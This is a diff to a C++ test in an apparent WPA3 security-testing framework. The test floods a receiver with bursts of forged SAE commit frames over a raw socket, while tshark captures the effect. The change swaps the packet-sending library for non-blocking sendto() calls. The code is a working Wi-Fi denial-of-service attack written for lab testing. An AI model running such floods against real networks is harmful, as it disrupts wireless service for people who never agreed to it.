@@ -1,34 +1,27 @@
 #include "attacks/DoS_soft/bl0ck/bl0ck.h"
 #include "config/RunStatus.h"
 #include <chrono>
+#include <sys/socket.h>
 #include <thread>
-
 #include "attacks/DoS_hard/cookie_guzzler/cookie_guzzler.h"
 #include "observer/tshark_wrapper.h"
 #include "system/hw_capabilities.h"
-
 namespace wpa3_tester::test_sae_commit_monitor{
 using namespace std;
 using namespace filesystem;
-using namespace Tins;
 using namespace chrono;
-
 void speed_observation_start(RunStatus &rs){
 	const MacAddr rx_mac(rs.get_actor("receiver").get(SK::mac));
 	const MacAddr tx_mac(rs.get_actor("transceiver").get(SK::mac));
-
 	const string mac_filter = "(wlan host " + rx_mac.to_string() + " or wlan host " + tx_mac.to_string() + ")";
-
 	observer::tshark::start_tshark(rs, "receiver", mac_filter);
 	observer::tshark::start_tshark(rs, "transceiver", mac_filter);
 }
-
 void run_attack(RunStatus &rs){
 	const MacAddr rx_mac(rs.get_actor("receiver").get(SK::mac));
 	const MacAddr tx_mac(rs.get_actor("transceiver").get(SK::mac));
 	speed_observation_start(rs);
-
-	PacketSender sender(rs.get_actor("transceiver").get(SK::iface));
+	auto sock = bl0ck_attack::get_unblocking_socket(rs.get_actor("transceiver").get(SK::iface));
 	this_thread::sleep_for(seconds(5));
 	constexpr size_t BURST_SIZE = 128;
 	sae_helper::SAEPair sae_params{};
@@ -42,11 +35,13 @@ void run_attack(RunStatus &rs){
 		0x44, 0x45, 0x46, 0x47, 0x48, 0x49, 0x4a, 0x4b, 0x4c, 0x4d, 0x4e, 0x4f, 0x50, 0x51, 0x52, 0x53, 0x54, 0x55,
 		0x56, 0x57, 0x58, 0x59, 0x5a, 0x5b, 0x5c, 0x5d, 0x5e, 0x5f
 	};
-	auto cg_frame = sae_helper::make_sae_commit(rx_mac, tx_mac, sae_params);
-	for(size_t i = 0; i < BURST_SIZE; ++i){ sender.send(cg_frame); }
+	const auto cg_frame = sae_helper::make_sae_commit(rx_mac, tx_mac, sae_params);
+	for(size_t i = 0; i < BURST_SIZE; ++i) {
+		sendto(sock.fd, cg_frame.data(), cg_frame.size(), MSG_DONTWAIT,
+			reinterpret_cast<const sockaddr *>(&sock.addr), sizeof(sock.addr));
+	}
 	this_thread::sleep_for(seconds(5));
 }
-
 void stats_attack(const RunStatus &rs){
 	observer::tshark::tshark_graph(rs, "receiver");
 }
